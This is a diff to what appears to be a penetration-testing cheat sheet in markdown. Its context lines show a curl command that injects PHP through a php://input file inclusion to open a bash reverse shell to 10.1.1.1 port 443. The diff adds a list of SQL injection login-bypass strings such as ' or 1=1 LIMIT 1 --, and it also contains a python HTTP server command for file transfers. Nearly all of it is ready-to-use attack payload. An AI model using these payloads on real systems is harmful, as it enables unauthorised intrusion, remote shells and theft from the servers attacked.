@@ -86,10 +86,18 @@
 
 `curl -s --data "<? echo shell_exec('bash -i >& /dev/tcp/10.1.1.1/443 0>&1');?>" "http://target/admin.php?path=php://input%00"`
 
-### * File Transfers
+##### Web SQL Bypasses        
+`' or 1=1 LIMIT 1 --`    
+`' or 1=1 LIMIT 1 -- -`    
+`' or 1=1 LIMIT 1#`    
+`'or 1#`    
+`' or 1=1 --`    
+`' or 1=1 -- -`    
+
+### * File Transfers    
 
 ***
-##### Running a Python Web HTTP Server
+##### Running a Python Web HTTP Server    
 
 `python -m SimpleHTTPServer 80`
 
